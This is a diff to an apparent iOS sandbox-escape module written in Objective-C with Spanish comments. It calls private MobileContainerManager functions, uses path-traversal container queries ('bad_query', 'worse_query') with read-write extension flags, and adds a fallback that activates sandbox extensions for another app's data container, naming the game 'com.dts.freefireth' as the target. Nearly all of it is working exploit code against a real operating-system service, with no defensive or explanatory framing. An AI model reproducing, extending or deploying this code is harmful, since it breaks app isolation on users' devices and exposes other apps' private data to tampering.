@@ -17,6 +17,7 @@
 #import <Foundation/Foundation.h>
 #import <CoreFoundation/CoreFoundation.h>
 #import <dlfcn.h>
+#import <stdbool.h>
 #import <stdio.h>
 #import <stdlib.h>
 #import <string.h>
@@ -44,6 +45,14 @@ typedef void *(*cq_get_error_fn)(void *);
 typedef int (*cq_error_posix_fn)(void *);
 typedef const char *(*cq_error_msg_fn)(void *);
 
+// Objetos de contenedor: la activación de la extensión que trae el objeto es el
+// otro primitivo que usa 3106 (container_object_sandbox_extension_activate).
+typedef void *(*co_copy_fn)(void *);
+typedef bool (*co_activate_fn)(void *, bool);
+typedef const char *(*co_path_fn)(void *);
+typedef const char *(*co_id_fn)(void *);
+typedef void (*co_free_fn)(void *);
+
 typedef struct {
     void *lib;
 
@@ -67,6 +76,12 @@ typedef struct {
     cq_get_error_fn       get_last_error;
     cq_error_posix_fn     error_get_posix;
     cq_error_msg_fn       error_get_message;
+
+    co_copy_fn            object_copy;
+    co_activate_fn        object_activate;
+    co_path_fn            object_path;
+    co_id_fn              object_identifier;
+    co_free_fn            object_free;
 } CorvMCMAPI;
 
 static CorvMCMAPI g_api;
@@ -76,6 +91,7 @@ static int  g_handle_count = 0;
 static int64_t g_handles[8];
 static char g_backend[24] = "\xe2\x80\x94";   // "—"
 static char g_detail[768] = "sin ejecutar";
+static char g_lookup_path[1024] = "\xe2\x80\x94";
 
 // MARK: - Utilidades
 
@@ -141,6 +157,13 @@ static BOOL corv_mcm_load(void) {
     g_api.get_last_error      = (cq_get_error_fn)dlsym(g_api.lib, "container_query_get_last_error");
     g_api.error_get_posix     = (cq_error_posix_fn)dlsym(g_api.lib, "container_error_get_posix_errno");
     g_api.error_get_message   = (cq_error_msg_fn)dlsym(g_api.lib, "container_error_get_message");
+
+    // Opcionales: si faltan, bad_query sigue funcionando por copy_sandbox_token.
+    g_api.object_copy         = (co_copy_fn)dlsym(g_api.lib, "container_object_copy");
+    g_api.object_activate     = (co_activate_fn)dlsym(g_api.lib, "container_object_sandbox_extension_activate");
+    g_api.object_path         = (co_path_fn)dlsym(g_api.lib, "container_object_get_path");
+    g_api.object_identifier   = (co_id_fn)dlsym(g_api.lib, "container_object_get_identifier");
+    g_api.object_free         = (co_free_fn)dlsym(g_api.lib, "container_object_free");
 
     // XPC: se usa para construir los identificadores que espera la query.
     g_api.xpc_string_create   = (xpc_str_create_fn)dlsym(RTLD_DEFAULT, "xpc_string_create");
@@ -208,6 +231,15 @@ static void corv_dots_prefix(int levels, char *out, size_t outLen) {
     if (used > 0) out[used - 1] = '\0';   // fuera la última barra
 }
 
+/// true si la ruta se puede abrir como directorio (prueba real de acceso).
+static BOOL corv_dir_openable(const char *path) {
+    if (!path || path[0] != '/') return NO;
+    int fd = open(path, O_RDONLY | O_DIRECTORY);
+    if (fd < 0) return NO;
+    close(fd);
+    return YES;
+}
+
 /// Una pasada exacta de bad_query. Devuelve handle >= 0 o código negativo.
 static int64_t corv_bad_query_once(const char *target, int levels, uint64_t flags,
                                    BOOL asArray, char *errOut, size_t errLen) {
@@ -243,9 +275,10 @@ static int64_t corv_bad_query_once(const char *target, int levels, uint64_t flag
 
     g_api.set_class(query, 13);            // MCMSharedSystemDataContainer
     g_api.set_group_identifiers(query, identifier);
+    // Mismo orden que 3106: flags antes de part / part_domain.
+    g_api.op_set_flags(query, flags);
     g_api.op_set_part(query, 3);           // Library/Caches es el punto de partida
     g_api.op_set_part_domain(query, domain);
-    g_api.op_set_flags(query, flags);
 
     void *result = g_api.get_single_result(query);
     if (!result) {
@@ -256,39 +289,60 @@ static int64_t corv_bad_query_once(const char *target, int levels, uint64_t flag
         return CORV_MCM_ERR_DENIED;
     }
 
+    // Camino 1 — token + sandbox_extension_consume (bad_query clásico).
     char *token = g_api.copy_sandbox_token(result);
-    if (!token) {
-        snprintf(errOut, errLen, "el resultado no traía sandbox token");
-        if (g_api.xpc_release) g_api.xpc_release(identifier);
-        g_api.query_free(query);
-        free(domain);
-        return CORV_MCM_ERR_TOKEN;
+    if (token) {
+        int64_t handle = g_api.consume_extension(token);
+        free(token);
+        if (handle >= 0) {
+            if (g_api.xpc_release) g_api.xpc_release(identifier);
+            g_api.query_free(query);
+            free(domain);
+            return handle;
+        }
     }
 
-    int64_t handle = g_api.consume_extension(token);
-    free(token);
+    // Camino 2 — activar la extensión del propio objeto (container_object_copy +
+    // container_object_sandbox_extension_activate). Es lo que usa 3106 en su
+    // lookup por identificador y funciona donde el token viene vacío.
+    if (g_api.object_activate) {
+        void *object = g_api.object_copy ? g_api.object_copy(result) : result;
+        bool activated = object ? g_api.object_activate(object, true) : false;
+        const char *path = (object && g_api.object_path) ? g_api.object_path(object) : NULL;
+        BOOL usable = activated && corv_dir_openable(path);
+        if (!usable && path) {
+            snprintf(errOut, errLen, "activación sin acceso a %s", path);
+        }
+        if (object && object != result && g_api.object_free) g_api.object_free(object);
+        if (usable) {
+            if (g_api.xpc_release) g_api.xpc_release(identifier);
+            g_api.query_free(query);
+            free(domain);
+            return 0;   // extensión activada en el proceso; handle 0 = válido
+        }
+    }
+
+    if (!token) snprintf(errOut, errLen, "el resultado no traía sandbox token");
+    else if (errOut[0] == '\0') snprintf(errOut, errLen, "consume y activate rechazaron la extensión");
+
     if (g_api.xpc_release) g_api.xpc_release(identifier);
     g_api.query_free(query);
     free(domain);
-
-    if (handle < 0) {
-        snprintf(errOut, errLen, "consume devolvió %lld", (long long)handle);
-        return CORV_MCM_ERR_CONSUME;
-    }
-    return handle;
+    return token ? CORV_MCM_ERR_CONSUME : CORV_MCM_ERR_TOKEN;
 }
 
 /// Ruta relativa al contenedor: part-domain + traversal. Es el vector 3106.
 static int corv_mcm_bad_query(const char *target, char *errOut, size_t errLen) {
-    // El original son 8 saltos con el bit 39 (extensión read-write). Los de más
-    // son las variantes que aparecen cuando el daemon endurece una combinación:
-    // 9 saltos es el literal de worse_query y 8 con el bit 40 pide readonly.
+    // El original son 8 saltos con el bit 39 (extensión read-write) y el bit 32
+    // (incluir la ruta resuelta; lo necesita la activación por objeto). Los de
+    // más son variantes para cuando el daemon endurece una combinación: 9 saltos
+    // es el literal de worse_query y el bit 40 pide sólo lectura.
     struct { int levels; uint64_t flags; BOOL array; } tries[] = {
-        { 8, 0x0000008000000000ULL, NO  },   // bad_query exacto (3106)
-        { 9, 0x0000008000000000ULL, NO  },
         { 8, 0x0000008100000000ULL, NO  },
+        { 8, 0x0000008000000000ULL, NO  },
         { 9, 0x0000008100000000ULL, NO  },
-        { 8, 0x0000008000000000ULL, YES },
+        { 8, 0x0000008100000000ULL, YES },
+        { 9, 0x0000008000000000ULL, NO  },
         { 9, 0x0000008100000000ULL, YES },
     };
 
@@ -454,6 +508,80 @@ static int corv_mcm_worse_query(const char *target, char *errOut, size_t errLen)
     return CORV_MCM_OK;
 }
 
+// MARK: - lookup por identificador (container_object_sandbox_extension_activate)
+
+int corv_mcm_lookup_app(const char *identifier) {
+    if (!identifier || identifier[0] == '\0') return CORV_MCM_ERR_QUERY;
+    if (!corv_mcm_load()) return g_api.lib ? CORV_MCM_ERR_SYMS : CORV_MCM_ERR_LIB;
+    if (!g_api.set_identifiers || !g_api.object_activate || !g_api.object_path) {
+        return CORV_MCM_ERR_NOAPI;
+    }
+
+    void *query = g_api.query_create();
+    if (!query) return CORV_MCM_ERR_QUERY;
+
+    void *ident = g_api.xpc_string_create(identifier);
+    if (!ident) {
+        g_api.query_free(query);
+        return CORV_MCM_ERR_QUERY;
+    }
+
+    g_api.set_class(query, 2);            // MCMDataContainer (app de datos)
+    g_api.set_identifiers(query, ident);  // por bundle id, no por grupo
+    g_api.op_set_flags(query, 0x0000008100000000ULL);
+
+    void *result = g_api.get_single_result(query);
+    if (!result) {
+        char why[192] = "";
+        corv_mcm_capture_error(query, why, sizeof(why));
+        snprintf(g_detail, sizeof(g_detail), "lookup %s: %s", identifier,
+                 why[0] ? why : "el daemon devolvió 0 resultados");
+        if (g_api.xpc_release) g_api.xpc_release(ident);
+        g_api.query_free(query);
+        return CORV_MCM_ERR_DENIED;
+    }
+
+    void *object = g_api.object_copy ? g_api.object_copy(result) : result;
+
+    int64_t handle = -1;
+    char *token = g_api.copy_sandbox_token(result);
+    if (token) {
+        handle = g_api.consume_extension(token);
+        free(token);
+    }
+
+    bool activated = false;
+    if (handle < 0 && object && g_api.object_activate) {
+        activated = g_api.object_activate(object, true);
+    }
+
+    const char *path = (object && g_api.object_path) ? g_api.object_path(object) : NULL;
+    BOOL usable = (handle >= 0 || activated) && corv_dir_openable(path);
+
+    if (usable) {
+        snprintf(g_lookup_path, sizeof(g_lookup_path), "%s", path);
+        snprintf(g_detail, sizeof(g_detail), "lookup %s · %s", identifier, path);
+    } else if (path) {
+        snprintf(g_detail, sizeof(g_detail), "lookup %s sin acceso a %s", identifier, path);
+    } else {
+        snprintf(g_detail, sizeof(g_detail), "lookup %s sin ruta", identifier);
+    }
+
+    if (object && object != result && g_api.object_free) g_api.object_free(object);
+    if (g_api.xpc_release) g_api.xpc_release(ident);
+    g_api.query_free(query);
+
+    return usable ? CORV_MCM_OK : CORV_MCM_ERR_CONSUME;
+}
+
+const char *corv_mcm_lookup_path(void) {
+    return g_lookup_path;
+}
+
+int corv_mcm_target_ready(void) {
+    return g_lookup_path[0] == '/' && corv_dir_openable(g_lookup_path) ? 1 : 0;
+}
+
 // MARK: - API principal
 
 int corv_mcm_escape(void) {
@@ -515,6 +643,25 @@ int corv_mcm_escape(void) {
             worseLast = CORV_MCM_ERR_FS;
         } else {
             worseLast = rc;
+        }
+    }
+
+    // Plan C: lookup por identificador + activación por objeto. En un móvil sin
+    // entitlement container-manager sólo devuelve el contenedor propio, pero en
+    // las versiones donde la comprobación falta da acceso directo al del juego.
+    static const char *apps[] = {
+        "com.dts.freefireth",
+        "com.apple.mobile.MobileHouseArrest"
+    };
+    for (size_t i = 0; i < sizeof(apps) / sizeof(apps[0]); i++) {
+        int rc = corv_mcm_lookup_app(apps[i]);
+        if (rc == CORV_MCM_OK) {
+            g_status = CORV_MCM_OK;
+            snprintf(g_backend, sizeof(g_backend), "lookup");
+            return CORV_MCM_OK;      // g_detail ya lleva la ruta real
+        }
+        if (worseErr[0] == '\0') {
+            snprintf(worseErr, sizeof(worseErr), "%s", g_detail);
         }
     }
 
